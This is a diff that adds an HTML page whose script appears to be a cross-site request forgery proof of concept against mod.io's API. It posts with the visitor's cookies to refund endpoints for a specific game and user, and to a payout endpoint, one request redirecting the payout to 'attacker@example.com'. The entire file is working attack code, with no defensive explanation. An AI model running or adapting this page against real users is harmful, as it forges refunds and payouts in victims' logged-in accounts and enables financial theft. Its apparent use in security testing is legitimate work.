@@ -1,0 +1,17 @@
+<!DOCTYPE html><html><body><pre id="out">running...</pre><script>
+async function call(name, url, body) {
+  try {
+    const r = await fetch(url, {method:'POST', credentials:'include', headers:{'Content-Type':'text/plain'}, body: body});
+    const t = await r.text();
+    return name + ' ' + r.status + ' ' + t;
+  } catch(e) { return name + ' ERROR ' + e; }
+}
+(async () => {
+  const out = [];
+  out.push(await call('F1-refund-empty', 'https://mod.io/v1/cogs/games/14889/users/68991967/refund', '{}'));
+  out.push(await call('F2-refund-tx', 'https://mod.io/v1/cogs/games/14889/users/68991967/refund', JSON.stringify({transaction_id:12345})));
+  out.push(await call('F3-payout-empty', 'https://mod.io/v1/cogs/me/payout', '{}'));
+  out.push(await call('F4-payout-email', 'https://mod.io/v1/cogs/me/payout', JSON.stringify({email:'attacker@example.com'})));
+  document.getElementById('out').textContent = out.join('\n\n');
+})();
+</script></body></html>
